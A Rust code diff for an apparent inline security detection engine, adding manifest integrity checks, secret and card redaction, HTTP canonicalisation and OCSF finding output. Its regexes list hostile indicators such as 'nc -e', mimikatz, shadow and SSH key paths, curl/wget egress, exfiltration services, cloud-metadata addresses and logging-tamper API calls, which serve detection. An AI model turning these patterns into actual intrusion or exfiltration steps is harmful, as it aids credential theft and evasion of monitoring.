@@ -1,17 +1,15 @@
 //! Alderson native Rust inference engine:
 //! - Dual-graph ONNX Runtime (`encoder.onnx` / `encoder_int8.onnx` + `state_step.onnx`)
 //! - Fixed-bucket tokenization (`L in {64, 128, 256}`) via Hugging Face Rust `tokenizers`
-//! - Fixed `2.0 KB` `half::f16` (`[4, 256]`) O(1) bounded true-LRU Actor & Target states per `tenant_id`
-//! - Fixed-memory Count-Min `RaritySketch` (128 KB/tenant) replacing unbounded `op_transitions`
-//! - Per-tenant locking (`RwLock<HashMap<String, Arc<Mutex<TenantStore>>>>`)
+//! - Fixed `2.0 KB` `half::f16` (`[4, 256]`) bounded LRU Actor & Target states per `tenant_id`
 //! - PII/secret redaction, deterministic inline HTTP syntax checks, O(1) entity context features
 //! - Root-cause evidence buffer, OCSF v1.x `class_uid=2004`, and Prometheus `/metrics`
 
 use std::collections::{HashMap, HashSet, VecDeque};
 use std::fs;
-use std::path::{Path, PathBuf};
-use std::sync::{Arc, Mutex, RwLock};
-use std::time::{Instant, SystemTime, UNIX_EPOCH};
+use std::path::{Component, Path, PathBuf};
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
 use anyhow::{anyhow, Context, Result};
 use half::f16;
@@ -24,9 +22,78 @@ use sha2::{Digest, Sha256};
 use tokenizers::Tokenizer;
 
 use crate::hooks::HookDispatcher;
+use crate::sql_guard::{head_tail_utf8, truncate_utf8, SqlGuard};
+use crate::waf_lexers::{
+    has_scanner_ua_token, is_binary_http_body, is_strictly_safe_http_fastpath, normalize_body_part,
+    normalize_header_val, normalize_rfc3986_safe_path, normalize_url_part_neural,
+    Stage1Prefilter, WafLexers,
+};
 
 pub const CONTEXT_FEATURE_DIM: usize = 40;
 pub const NUM_STAGES: usize = 8;
+const MAX_TENANTS: usize = 1_024;
+const MAX_TARGETS_PER_TENANT: usize = 50_000;
+const NONE_IDX: usize = usize::MAX;
+const RARITY_SKETCH_DEPTH: usize = 4;
+const RARITY_SKETCH_WIDTH: usize = 8192; // 4 * 8192 * 4B = 128 KB fixed per tenant
+
+fn lock_unpoisoned<T>(m: &Mutex<T>) -> std::sync::MutexGuard<'_, T> {
+    m.lock().unwrap_or_else(|e| e.into_inner())
+}
+
+fn safe_bundle_path(bundle_dir: &Path, rel: &str) -> Result<PathBuf> {
+    let trimmed = rel.trim();
+    if trimmed.is_empty() {
+        return Err(anyhow!("manifest contains an empty artifact filename"));
+    }
+    let p = Path::new(trimmed);
+    if p.is_absolute() {
+        return Err(anyhow!(
+            "manifest artifact path '{}' must be relative to bundle directory",
+            trimmed
+        ));
+    }
+    for comp in p.components() {
+        match comp {
+            Component::Normal(_) => {}
+            _ => {
+                return Err(anyhow!(
+                    "manifest artifact path '{}' contains disallowed path component",
+                    trimmed
+                ));
+            }
+        }
+    }
+    Ok(bundle_dir.join(p))
+}
+
+fn verify_manifest_sha256(
+    manifest: &ModelManifest,
+    name: &str,
+    path: &Path,
+) -> Result<()> {
+    let expected = manifest
+        .sha256
+        .get(name)
+        .map(|s| s.trim())
+        .filter(|s| s.len() == 64 && s.bytes().all(|b| b.is_ascii_hexdigit()))
+        .ok_or_else(|| {
+            anyhow!(
+                "manifest sha256 missing or invalid digest for required artifact '{}'",
+                name
+            )
+        })?;
+    let got = sha256_path(path)?;
+    if !got.eq_ignore_ascii_case(expected) {
+        return Err(anyhow!(
+            "SHA-256 mismatch for {}: expected {} got {}",
+            name,
+            expected,
+            got
+        ));
+    }
+    Ok(())
+}
 pub const STAGE_NAMES: [&str; NUM_STAGES] = [
     "recon",
     "initial_access",
@@ -51,7 +118,18 @@ pub struct ModelManifest {
     pub max_length: usize,
     pub fixed_buckets: Vec<usize>,
     pub default_threshold: f32,
+    #[allow(dead_code)]
     pub inline_threshold: f32,
+    #[serde(default)]
+    pub inline_neural_block_threshold: Option<f32>,
+    #[serde(default)]
+    pub inline_neural_solo_threshold: Option<f32>,
+    #[serde(default)]
+    pub stage1_prefilter: Option<String>,
+    #[serde(default)]
+    pub prefilter_safe_threshold: Option<f32>,
+    #[serde(default)]
+    pub prefilter_concordance_threshold: Option<f32>,
     pub default_encoder: String,
     pub int8_encoder: String,
     pub state_step: String,
@@ -148,6 +226,18 @@ impl ScoreDecision {
             "allow" | "allowlisted" => 1,
             _ => 99,
         };
+        let conf_score =
+            (100.0 / (1.0 + (-self.entity_score.clamp(-20.0, 20.0)).exp())).round() as i64;
+        let attacks: Vec<serde_json::Value> = self
+            .active_stages
+            .iter()
+            .map(|(st, prob)| {
+                serde_json::json!({
+                    "tactic": {"name": st},
+                    "confidence": prob,
+                })
+            })
+            .collect();
         serde_json::json!({
             "class_uid": 2004,
             "class_name": "Detection Finding",
@@ -160,15 +250,18 @@ impl ScoreDecision {
             "severity": sev_name,
             "action_id": act_id,
             "action": self.tier,
+            "status_id": 1,
+            "confidence_score": conf_score,
             "metadata": {
                 "version": "1.3.0",
-                "product": {"name": "Alderson", "vendor_name": "alderson", "version": "1.0.0"},
+                "product": {"name": "Alderson", "vendor_name": "alderson", "version": env!("CARGO_PKG_VERSION")},
                 "tenant_uid": self.tenant_id,
             },
             "finding_info": {
                 "uid": format!("{}:{}:{}", self.tenant_id, self.entity_id, (self.ts * 1000.0) as i64),
                 "title": format!("Alderson {} on {} ({})", self.tier, self.surface, self.entity_id),
                 "analytic": {"name": "Alderson", "type": "Inline Streaming Sensor"},
+                "attacks": attacks,
             },
             "actor": {"user": {"uid": self.entity_id}},
             "resources": [{"uid": self.target_id, "type": self.surface}],
@@ -187,46 +280,115 @@ impl ScoreDecision {
 
 struct CompiledDetectors {
     jwt_re: Regex,
-    secret_re: Regex,
+    auth_scheme_re: Regex,
+    api_hdr_re: Regex,
+    secret_tok_re: Regex,
+    kv_secret_re: Regex,
+    json_secret_re: Regex,
+    pan_re: Regex,
+    exploit_meta_re: Regex,
     ssn_re: Regex,
-    sqli_re: Regex,
-    xss_re: Regex,
-    cmdi_re: Regex,
-    lfi_re: Regex,
-    ssti_re: Regex,
-    ssrf_re: Regex,
+    sql_guard: SqlGuard,
+    waf_lexers: WafLexers,
     priv_re: Regex,
+    cloud_tamper_re: Regex,
     egress_re: Regex,
     denied_re: Regex,
     auto_role_re: Regex,
     readonly_meta_re: Regex,
     op_re: Regex,
     bin_re: Regex,
+    mcp_re: Regex,
     path_re: Regex,
     pod_re: Regex,
     host_re: Regex,
     res_re: Regex,
 }
 
+#[allow(clippy::manual_is_multiple_of)]
+fn is_luhn_valid(digits: &str) -> bool {
+    let b = digits.as_bytes();
+    if !(13..=19).contains(&b.len()) || !b.iter().all(|c| c.is_ascii_digit()) {
+        return false;
+    }
+    let mut total = 0u32;
+    let mut alt = false;
+    for &ch in b.iter().rev() {
+        let mut d = (ch - b'0') as u32;
+        if alt {
+            d *= 2;
+            if d > 9 {
+                d -= 9;
+            }
+        }
+        total += d;
+        alt = !alt;
+    }
+    total % 10 == 0
+}
+
+fn secret_redaction_tag(key_low: &str) -> &'static str {
+    if matches!(
+        key_low,
+        "credit_card" | "card_number" | "cardnumber" | "cc_num" | "ccnum" | "pan" | "cvv" | "cvc"
+    ) {
+        "REDACTED_CC"
+    } else if matches!(key_low, "ssn" | "social_security") {
+        "REDACTED_SSN"
+    } else {
+        "REDACTED_SECRET"
+    }
+}
+
+fn header_sort_priority(formatted: &str) -> (u8, &str) {
+    let name = formatted.split(':').next().unwrap_or("").trim();
+    let prio = if name.eq_ignore_ascii_case("content-type")
+        || name.eq_ignore_ascii_case("transfer-encoding")
+        || name.eq_ignore_ascii_case("content-length")
+    {
+        0
+    } else if name.eq_ignore_ascii_case("authorization")
+        || name.eq_ignore_ascii_case("cookie")
+        || name.eq_ignore_ascii_case("user-agent")
+        || name.eq_ignore_ascii_case("host")
+    {
+        1
+    } else if name.eq_ignore_ascii_case("referer")
+        || name.eq_ignore_ascii_case("origin")
+        || name.eq_ignore_ascii_case("x-forwarded-for")
+        || name.eq_ignore_ascii_case("x-forwarded-host")
+    {
+        2
+    } else {
+        3
+    };
+    (prio, formatted)
+}
+
 impl CompiledDetectors {
     fn new() -> Self {
+        let sensitive_keys = "password|passwd|pwd2|pwd|pass2|passphrase|pass|client_secret|secret|api_key|apikey|access_token|refresh_token|id_token|auth_token|private_key|credit_card|card_number|cardnumber|cc_num|ccnum|pan|cvv|cvc|social_security|ssn|iban|pin";
         Self {
-            jwt_re: Regex::new(r"eyJ[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{10,}").unwrap(),
-            secret_re: Regex::new(r"(?i)\b(bearer\s+[A-Za-z0-9\-._~+/]{16,}=*|AKIA[0-9A-Z]{16}|ghp_[A-Za-z0-9]{30,}|sk-[A-Za-z0-9]{20,})").unwrap(),
+            jwt_re: Regex::new(r"\beyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\b").unwrap(),
+            auth_scheme_re: Regex::new(r"(?i)\b(bearer|basic|token|apikey)\s+([^\s;,\r\n]{8,})").unwrap(),
+            api_hdr_re: Regex::new(r"(?i)\b(x-api-key|api-key|x-auth-token|x-access-token):\s*([^\s;,\r\n]{8,})").unwrap(),
+            secret_tok_re: Regex::new(r"\b(?:(?:AKIA|ASIA|AGPA|AIDA)[0-9A-Z]{16}|(?:ghp|gho)_[A-Za-z0-9]{30,}|github_pat_[A-Za-z0-9_]{20,}|sk_(?:live|test)_[A-Za-z0-9]{16,}|sk-[A-Za-z0-9]{20,})\b").unwrap(),
+            kv_secret_re: Regex::new(&format!(r"(?i)(^|[&?\s,;=])({})=([^&\r\n\s]*)", sensitive_keys)).unwrap(),
+            json_secret_re: Regex::new(&format!(r#"(?i)"({})"\s*:\s*"([^"\r\n]*)""#, sensitive_keys)).unwrap(),
+            pan_re: Regex::new(r"\b(?:4\d{3}|5[1-5]\d{2}|3[47]\d{2}|6(?:011|5\d{2}))(?:[ -]?\d{4}){2,3}\b").unwrap(),
+            exploit_meta_re: Regex::new(r#"(?i)(?:['"`<>|;$\\{}\[\]()]|\.\.|%00|<nul>|<crlf>|<bad_utf8>|--|/\*|\*/|\b(?:select|union|drop|insert|update|delete|exec|script|javascript|onload|onerror|jndi|ldap|etc/passwd)\b)"#).unwrap(),
             ssn_re: Regex::new(r"\b\d{3}-\d{2}-\d{4}\b").unwrap(),
-            sqli_re: Regex::new(r"(?i)(?:union\s+(?:all\s+)?select\b|'\s*(?:or|and)\s+['\d]+=|;\s*(?:drop|delete|insert|update)\s+|sleep\(\d+\)|waitfor\s+delay|information_schema\b)").unwrap(),
-            xss_re: Regex::new(r"(?i)(?:<script\b|javascript:|on(?:error|load|mouseover|focus)\s*=|<iframe\b|<svg\b[^>]*onload)").unwrap(),
-            cmdi_re: Regex::new(r"(?i)(?:[;|&`]\s*(?:cat|id|whoami|uname|curl|wget|nc|bash|sh|python)\b|\$\([^)]+\)|/bin/(?:ba)?sh)").unwrap(),
-            lfi_re: Regex::new(r"(?i)(?:\.\./\.\./|/etc/passwd|/etc/shadow|win\.ini|php://filter)").unwrap(),
-            ssti_re: Regex::new(r"(?i)(?:\$\{jndi:(?:ldap|rmi|dns)://|\{\{\s*\d+\s*[\*\+]\s*\d+\s*\}\}|<!ENTITY\s+\w+\s+SYSTEM)").unwrap(),
-            ssrf_re: Regex::new(r"(?i)(?:169\.254\.169\.254|metadata\.google\.internal|file:///etc/)").unwrap(),
-            priv_re: Regex::new(r"(?i)(?:secretsmanager:|kms:|sts:AssumeRole|iam:(?:Create|Attach|Put|Add|Update|PassRole)|keyvault|SecretGet|exec_shell|sudo\b|/etc/shadow|/root/\.ssh|mimikatz|export_db|\bnc\s+-e\b|os\.system\()").unwrap(),
-            egress_re: Regex::new(r"(?i)(?:webhook|pastebin|oast\.|interact\.sh|ngrok|burpcollaborator|discord\.com/api/webhooks|transfer\.sh|169\.254\.169\.254|metadata\.google\.internal)").unwrap(),
-            denied_re: Regex::new(r"(?i)(?:err=(?:AccessDenied|Unauthorized|Forbidden)|status=Failure|code=403|code=401)").unwrap(),
+            sql_guard: SqlGuard::new(),
+            waf_lexers: WafLexers::new(),
+            priv_re: Regex::new(r"(?i)(?:secretsmanager:|kms:(?:Decrypt|ScheduleKeyDeletion|DisableKey)|sts:AssumeRole|iam:(?:Create|Attach|Put|Add|Update|PassRole|Consent)|cloudtrail:(?:DeleteTrail|StopLogging|UpdateTrail|PutEventSelectors)|guardduty:(?:DeleteDetector|DisassociateFromMasterAccount|UpdateDetector)|config:(?:StopConfigurationRecorder|DeleteConfigurationRecorder)|keyvault|SecretGet|SecretList|AddServicePrincipalCredentials|exec_shell|chmod\s+\+x|sudo\b|/etc/shadow|/root/\.ssh|lsass|mimikatz|export_db|dump_secrets|grant_role|modify_policy|\bnc\s+-e\b|os\.system\()").unwrap(),
+            cloud_tamper_re: Regex::new(r"(?i)\bop=(?:cloudtrail:(?:DeleteTrail|StopLogging)|guardduty:(?:DeleteDetector|DisassociateFromMasterAccount)|config:(?:StopConfigurationRecorder|DeleteConfigurationRecorder))\b").unwrap(),
+            egress_re: Regex::new(r"(?i)(?:webhook|pastebin|oast\.|interact\.sh|ngrok|burpcollaborator|discord\.com/api/webhooks|transfer\.sh|curl\s+.*https?://|wget\s+.*https?://|http_post|send_email|upload_external|exfil|169\.254\.169\.254|metadata\.google\.internal)").unwrap(),
+            denied_re: Regex::new(r"(?i)(?:err=(?:AccessDenied|Unauthorized|Forbidden|Client\.UnauthorizedOperation|InvalidClientTokenId)|status=Failure|code=403|code=401)").unwrap(),
             auto_role_re: Regex::new(r"(?i)(?:\bservice\b|\bci\b|\bdaemon\b|ir_automation|responder|backup|datadog|prometheus|healthcheck)").unwrap(),
             readonly_meta_re: Regex::new(r"(?i)op=(?:sts:GetCallerIdentity|iam:ListRoles|iam:GetRole|s3:(?:ListBuckets|ListObjects|GetObject|HeadObject|PutObject)|ec2:(?:DescribeInstances|DescribeSnapshots)|rds:DescribeDBInstances|logs:GetLogEvents|cloudwatch:(?:GetMetricData|PutMetricData)|kms:ListKeys|keyvault:SecretList|vault:list|healthcheck)").unwrap(),
             op_re: Regex::new(r"\bop=([^\s|]+)").unwrap(),
             bin_re: Regex::new(r"\b(?:bin|cmd)=([^\s|]+)").unwrap(),
+            mcp_re: Regex::new(r"\bop=mcp:([^:\s|]+)").unwrap(),
             path_re: Regex::new(r"\bpath=([^\s|?]+)").unwrap(),
             pod_re: Regex::new(r"\bpod=([^\s|]+)").unwrap(),
             host_re: Regex::new(r"\bhost=([^\s|]+)").unwrap(),
@@ -236,60 +398,218 @@ impl CompiledDetectors {
 
     fn extract_op_key(&self, canon: &str, surface: &str) -> String {
         if let Some(c) = self.op_re.captures(canon) {
-            let op = &c[1][..c[1].len().min(64)];
+            let op = truncate_utf8(&c[1], 64);
             if (op == "execve" || op == "process_exec" || op == "openat" || op == "read" || op == "write")
                 && surface == "host_ebpf"
             {
                 if let Some(bc) = self.bin_re.captures(canon) {
-                    return format!("ebpf:{}:{}", op, &bc[1][..bc[1].len().min(48)]);
+                    return format!("ebpf:{}:{}", op, truncate_utf8(&bc[1], 48));
                 }
                 if let Some(pc) = self.path_re.captures(canon) {
-                    return format!("ebpf:{}:{}", op, &pc[1][..pc[1].len().min(48)]);
+                    return format!("ebpf:{}:{}", op, truncate_utf8(&pc[1], 48));
                 }
             }
             return op.to_string();
         }
         if surface == "http_waf" {
             if let Some(c) = self.path_re.captures(canon) {
-                return format!("http:{}", &c[1][..c[1].len().min(48)]);
+                return format!("http:{}", truncate_utf8(&c[1], 48));
             }
             return "http:/".to_string();
         }
         String::new()
     }
 
+    fn is_syntax_safe_secret(&self, val: &str) -> bool {
+        let v = val.trim();
+        !v.is_empty() && v.len() <= 4096 && !self.exploit_meta_re.is_match(v)
+    }
+
     fn scrub_pii(&self, text: &str) -> String {
-        let s1 = self.jwt_re.replace_all(text, "REDACTED_JWT");
-        let s2 = self.secret_re.replace_all(&s1, "REDACTED_SECRET");
-        let s3 = self.ssn_re.replace_all(&s2, "REDACTED_SSN");
-        s3.into_owned()
+        // 1. Syntax-safe form/query KV secrets
+        let s1 = self.kv_secret_re.replace_all(text, |caps: &regex::Captures<'_>| {
+            let prefix = &caps[1];
+            let key = &caps[2];
+            let val = &caps[3];
+            if !self.is_syntax_safe_secret(val) {
+                return caps[0].to_string();
+            }
+            let tag = secret_redaction_tag(&key.to_ascii_lowercase());
+            format!("{}{}={}", prefix, key, tag)
+        });
+        // 2. Syntax-safe JSON KV secrets
+        let s2 = self.json_secret_re.replace_all(&s1, |caps: &regex::Captures<'_>| {
+            let key = &caps[1];
+            let val = &caps[2];
+            if !self.is_syntax_safe_secret(val) {
+                return caps[0].to_string();
+            }
+            let tag = secret_redaction_tag(&key.to_ascii_lowercase());
+            format!(r#""{}":"{}""#, key, tag)
+        });
+        // 3. Syntax-safe Authorization: Bearer/Basic/Token/ApiKey credentials (preserves exploit payloads like `Bearer ../../../../etc/passwd`)
+        let s3 = self.auth_scheme_re.replace_all(&s2, |caps: &regex::Captures<'_>| {
+            let scheme = &caps[1];
+            let cred = &caps[2];
+            if !self.is_syntax_safe_secret(cred) {
+                return caps[0].to_string();
+            }
+            let tag = if self.jwt_re.is_match(cred) {
+                "REDACTED_JWT"
+            } else {
+                "REDACTED_SECRET"
+            };
+            format!("{} {}", scheme, tag)
+        });
+        // 4. Syntax-safe X-Api-Key / Api-Key / X-Auth-Token headers
+        let s4 = self.api_hdr_re.replace_all(&s3, |caps: &regex::Captures<'_>| {
+            let hdr = &caps[1];
+            let val = &caps[2];
+            if !self.is_syntax_safe_secret(val) {
+                return caps[0].to_string();
+            }
+            format!("{}:REDACTED_SECRET", hdr)
+        });
+        // 5. Bare JWTs, cloud/SCM/API tokens, SSNs, and Luhn-valid payment cards
+        let s5 = self.jwt_re.replace_all(&s4, "REDACTED_JWT");
+        let s6 = self.secret_tok_re.replace_all(&s5, "REDACTED_SECRET");
+        let s7 = self.ssn_re.replace_all(&s6, "REDACTED_SSN");
+        let s8 = self.pan_re.replace_all(&s7, |caps: &regex::Captures<'_>| {
+            let raw = &caps[0];
+            let digits: String = raw.chars().filter(|c| c.is_ascii_digit()).collect();
+            if is_luhn_valid(&digits) {
+                "REDACTED_CC".to_string()
+            } else {
+                raw.to_string()
+            }
+        });
+        s8.into_owned()
     }
 
     fn canonicalize(&self, raw: &str) -> String {
-        let scrubbed = self.scrub_pii(raw.trim());
-        if let Some(first_line) = scrubbed.lines().next() {
-            let parts: Vec<&str> = first_line.split_whitespace().collect();
-            if parts.len() >= 3
-                && matches!(parts[0], "GET" | "POST" | "PUT" | "DELETE" | "PATCH" | "HEAD" | "OPTIONS")
-                && parts.last().map(|s| s.starts_with("HTTP/")).unwrap_or(false)
-            {
-                let uri = parts[1..parts.len() - 1].join(" ");
-                let (path, query) = match uri.split_once('?') {
+        let trimmed = raw.trim();
+        if trimmed.starts_with('{') && trimmed.ends_with('}') {
+            let scrubbed = self.scrub_pii(trimmed);
+            if let Ok(val) = serde_json::from_str::<serde_json::Value>(&scrubbed) {
+                if let Some(c) = canonicalize_json_value(&val) {
+                    if !c.is_empty() {
+                        return c;
+                    }
+                }
+            }
+            return scrubbed;
+        }
+        if let Some(first_line) = trimmed.lines().next() {
+            let first_t = first_line.trim();
+            let parts: Vec<&str> = first_t.split_whitespace().collect();
+            let first_low = first_t.to_ascii_lowercase();
+            let is_bare_url = parts.len() == 1
+                && (first_low.starts_with("http://") || first_low.starts_with("https://"));
+            let is_http_req = parts.len() >= 2
+                && matches!(
+                    parts[0].to_ascii_uppercase().as_str(),
+                    "GET" | "POST" | "PUT" | "DELETE" | "PATCH" | "HEAD" | "OPTIONS" | "TRACE" | "CONNECT"
+                )
+                && (parts.last().map(|s| s.starts_with("HTTP/")).unwrap_or(false)
+                    || parts[1].starts_with('/')
+                    || parts[1].to_ascii_lowercase().starts_with("http://")
+                    || parts[1].to_ascii_lowercase().starts_with("https://"));
+            if is_http_req || is_bare_url {
+                let (method, mut uri) = if is_bare_url {
+                    ("GET".to_string(), parts[0].to_string())
+                } else {
+                    let has_ver = parts.len() >= 3
+                        && parts.last().map(|s| s.starts_with("HTTP/")).unwrap_or(false);
+                    let u = if has_ver {
+                        parts[1..parts.len() - 1].join(" ")
+                    } else {
+                        parts[1..].join(" ")
+                    };
+                    (parts[0].to_ascii_uppercase(), u)
+                };
+                let uri_low = uri.to_ascii_lowercase();
+                if uri_low.starts_with("http://") || uri_low.starts_with("https://") {
+                    if let Some((_, after)) = uri.split_once("://") {
+                        uri = match after.split_once('/') {
+                            Some((_, rest)) => format!("/{}", rest),
+                            None => "/".to_string(),
+                        };
+                    }
+                }
+                let (path_raw, query_raw) = match uri.split_once('?') {
                     Some((p, q)) => (p, Some(q)),
                     None => (uri.as_str(), None),
                 };
-                let rest: Vec<&str> = scrubbed.lines().skip(1).filter(|l| !l.trim().is_empty()).collect();
-                let mut out = format!("method={} path={}", parts[0], path);
+                let path = normalize_rfc3986_safe_path(&head_tail_utf8(
+                    &normalize_url_part_neural(path_raw),
+                    200,
+                ));
+                let query = query_raw.map(|q| head_tail_utf8(&normalize_url_part_neural(q), 360));
+
+                let mut hdrs: Vec<String> = Vec::new();
+                let mut content_type = String::new();
+                let mut content_encoding = String::new();
+                let (head_part, body_trimmed) = match trimmed
+                    .split_once("\r\n\r\n")
+                    .or_else(|| trimmed.split_once("\n\n"))
+                {
+                    Some((h, b)) => (h, b.trim()),
+                    None => (trimmed, ""),
+                };
+                // Pre-scan headers for smuggling cues (Transfer-Encoding or duplicate Content-Length)
+                let mut has_te = false;
+                let mut cl_count = 0usize;
+                for ln in head_part.lines().skip(1) {
+                    if let Some((hn, _)) = ln.split_once(':') {
+                        let hnl = hn.trim().to_ascii_lowercase();
+                        if hnl == "transfer-encoding" || hnl == "x-original-transfer-encoding" {
+                            has_te = true;
+                        } else if hnl == "content-length" {
+                            cl_count += 1;
+                        }
+                    }
+                }
+                let keep_content_length = has_te || cl_count > 1;
+                for ln in head_part.lines().skip(1) {
+                    if let Some((hn, hv_raw)) = ln.split_once(':') {
+                        let hnl = hn.trim().to_ascii_lowercase();
+                        let hvs = hv_raw.trim();
+                        if hnl == "content-type" {
+                            content_type = hvs.to_string();
+                        } else if hnl == "content-encoding" {
+                            content_encoding = hvs.to_string();
+                        }
+                        if hnl == "content-length" && keep_content_length {
+                            hdrs.push(format!("{}:{}", hn.trim(), truncate_utf8(hvs, 64)));
+                        } else if let Some(formatted) = filter_http_header(hn.trim(), hvs) {
+                            hdrs.push(formatted);
+                        }
+                    }
+                }
+                let mut out = format!("method={} path={}", method, path);
                 if let Some(q) = query {
-                    out.push_str(&format!(" query={}", q));
+                    if !q.is_empty() {
+                        out.push_str(&format!(" query={}", q));
+                    }
                 }
-                if !rest.is_empty() {
-                    out.push_str(&format!(" body={}", rest.join(" ")));
+                if !body_trimmed.is_empty() {
+                    if is_binary_http_body(body_trimmed, &content_type, &content_encoding) {
+                        out.push_str(&format!(" body=<binary_body len={}>", body_trimmed.len()));
+                    } else {
+                        let body_cap = head_tail_utf8(body_trimmed, 4096);
+                        let norm_b = normalize_body_part(&body_cap, 360);
+                        out.push_str(&format!(" body={}", norm_b));
+                    }
                 }
-                return out;
+                if !hdrs.is_empty() {
+                    hdrs.sort_by(|a, b| header_sort_priority(a).cmp(&header_sort_priority(b)));
+                    hdrs.truncate(4);
+                    out.push_str(&format!(" hdr={}", hdrs.join(" ; ")));
+                }
+                return self.scrub_pii(&out);
             }
         }
-        scrubbed
+        self.scrub_pii(trimmed)
     }
 
     fn detect_surface(&self, canon: &str, hint: &str) -> String {
@@ -302,7 +622,14 @@ impl CompiledDetectors {
         if canon.starts_with("method=") || canon.contains(" method=") {
             return "http_waf".to_string();
         }
-        if canon.contains("op=ebpf_") || canon.contains("op=process_") || canon.contains("bin=") || canon.contains("cmd=") {
+        if canon.contains("op=ebpf_")
+            || canon.contains("op=process_")
+            || canon.contains("op=file_")
+            || canon.contains("op=registry_")
+            || canon.contains("op=dns_query")
+            || canon.contains("bin=")
+            || canon.contains("cmd=")
+        {
             return "host_ebpf".to_string();
         }
         "cloud_iam".to_string()
@@ -316,20 +643,26 @@ impl CompiledDetectors {
         }
         if surface == "http_waf" {
             if let Some(c) = self.path_re.captures(canon) {
-                return format!("route:{}", &c[1][..c[1].len().min(80)]);
+                return format!("route:{}", truncate_utf8(&c[1], 80));
             }
             return "route:/".to_string();
         }
+        if surface == "mcp_agent" {
+            if let Some(c) = self.mcp_re.captures(canon) {
+                return format!("mcp:{}", truncate_utf8(&c[1], 80));
+            }
+            return "mcp:default".to_string();
+        }
         if surface == "host_ebpf" {
             if let Some(c) = self.pod_re.captures(canon) {
-                return format!("pod:{}", &c[1][..c[1].len().min(80)]);
+                return format!("pod:{}", truncate_utf8(&c[1], 80));
             }
             if let Some(c) = self.host_re.captures(canon) {
-                return format!("host:{}", &c[1][..c[1].len().min(80)]);
+                return format!("host:{}", truncate_utf8(&c[1], 80));
             }
         }
         if let Some(c) = self.res_re.captures(canon) {
-            return format!("res:{}", &c[1][..c[1].len().min(80)]);
+            return format!("res:{}", truncate_utf8(&c[1], 80));
         }
         if let Some(c) = self.op_re.captures(canon) {
             let svc = c[1].split(':').next().unwrap_or(&c[1]);
@@ -338,63 +671,15 @@ impl CompiledDetectors {
         format!("surface:{}", surface)
     }
 
-    fn url_decode_lossy(s: &str) -> String {
-        let bytes = s.as_bytes();
-        let mut out = Vec::with_capacity(bytes.len());
-        let mut i = 0;
-        while i < bytes.len() {
-            if bytes[i] == b'+' {
-                out.push(b' ');
-                i += 1;
-            } else if bytes[i] == b'%' && i + 2 < bytes.len() {
-                if let (Some(h1), Some(h2)) = ((bytes[i + 1] as char).to_digit(16), (bytes[i + 2] as char).to_digit(16)) {
-                    out.push(((h1 << 4) | h2) as u8);
-                    i += 3;
-                    continue;
-                }
-                out.push(bytes[i]);
-                i += 1;
-            } else {
-                out.push(bytes[i]);
-                i += 1;
-            }
-        }
-        String::from_utf8_lossy(&out).into_owned()
-    }
-
-    fn check_syntax(&self, canon: &str, surface: &str) -> ([f32; 8], bool, String) {
-        let mut flags = [0.0f32; 8];
-        if surface != "http_waf" && surface != "mcp_agent" {
-            return (flags, false, String::new());
-        }
-        let decoded = Self::url_decode_lossy(&Self::url_decode_lossy(canon));
-        let mut hits: Vec<&str> = Vec::new();
-        if self.sqli_re.is_match(&decoded) {
-            flags[0] = 1.0;
-            hits.push("sqli:syntax");
-        }
-        if self.xss_re.is_match(&decoded) {
-            flags[1] = 1.0;
-            hits.push("xss:tag_or_handler");
-        }
-        if self.cmdi_re.is_match(&decoded) {
-            flags[2] = 1.0;
-            hits.push("cmdi:shell_meta");
-        }
-        if self.lfi_re.is_match(&decoded) {
-            flags[3] = 1.0;
-            hits.push("lfi:path_traversal");
-        }
-        if self.ssti_re.is_match(&decoded) {
-            flags[4] = 1.0;
-            hits.push("ssti:template_or_jndi");
-        }
-        if self.ssrf_re.is_match(&decoded) {
-            flags[5] = 1.0;
-            hits.push("ssrf:imds_or_file");
-        }
-        let is_hit = !hits.is_empty();
-        (flags, is_hit, hits.join(","))
+    fn check_syntax(
+        &self,
+        raw: &str,
+        canon: &str,
+        surface: &str,
+        route_expected_prose: bool,
+    ) -> ([f32; 8], bool, String, bool) {
+        self.waf_lexers
+            .verify_http_full(&self.sql_guard, raw, canon, surface, route_expected_prose)
     }
 }
 
@@ -499,10 +784,6 @@ impl EntitySlot {
     }
 }
 
-const NONE_IDX: usize = usize::MAX;
-const RARITY_SKETCH_DEPTH: usize = 4;
-const RARITY_SKETCH_WIDTH: usize = 8192; // 4 * 8192 * 4B = 128 KB fixed per tenant
-
 struct LruNode<V> {
     key: String,
     val: V,
@@ -556,6 +837,11 @@ impl<V> BoundedLru<V> {
         self.stale.len()
     }
 
+    fn get(&self, key: &str) -> Option<&V> {
+        let &idx = self.index.get(key)?;
+        Some(&self.nodes[idx].val)
+    }
+
     fn unlink(&mut self, idx: usize) {
         let prev = self.nodes[idx].prev;
         let next = self.nodes[idx].next;
@@ -591,22 +877,22 @@ impl<V> BoundedLru<V> {
         }
     }
 
-    fn push_stale(&mut self, key: String, val: V, pinned: bool) {
+    fn push_stale(&mut self, key: String, val: V, pinned: bool, cap: usize) {
         if let Some(&si) = self.stale_index.get(&key) {
             let keep_pin = self.stale[si].pinned || pinned;
             self.stale[si] = StaleNode { key, val, pinned: keep_pin };
             return;
         }
-        if self.stale.len() < self.cap {
+        if self.stale.len() < cap {
             let pos = self.stale.len();
             self.stale_index.insert(key.clone(), pos);
             self.stale.push(StaleNode { key, val, pinned });
             return;
         }
-        let probe_limit = self.cap.min(16);
+        let probe_limit = cap.min(16);
         let mut chosen = NONE_IDX;
         for step in 0..probe_limit {
-            let cand = (self.stale_cursor + step) % self.cap;
+            let cand = (self.stale_cursor + step) % cap;
             if !self.stale[cand].pinned {
                 chosen = cand;
                 self.stale_cursor = cand + 1;
@@ -617,7 +903,7 @@ impl<V> BoundedLru<V> {
             if !pinned {
                 return;
             }
-            chosen = self.stale_cursor % self.cap;
+            chosen = self.stale_cursor % cap;
             self.stale_cursor += 1;
         }
         self.stale_index.remove(&self.stale[chosen].key);
@@ -627,13 +913,11 @@ impl<V> BoundedLru<V> {
 
     fn take_stale(&mut self, key: &str) -> Option<(V, bool)> {
         let si = self.stale_index.remove(key)?;
-        let last = self.stale.len() - 1;
         let removed = self.stale.swap_remove(si);
         if si < self.stale.len() {
             let moved_key = self.stale[si].key.clone();
             self.stale_index.insert(moved_key, si);
         }
-        let _ = last;
         Some((removed.val, removed.pinned))
     }
 
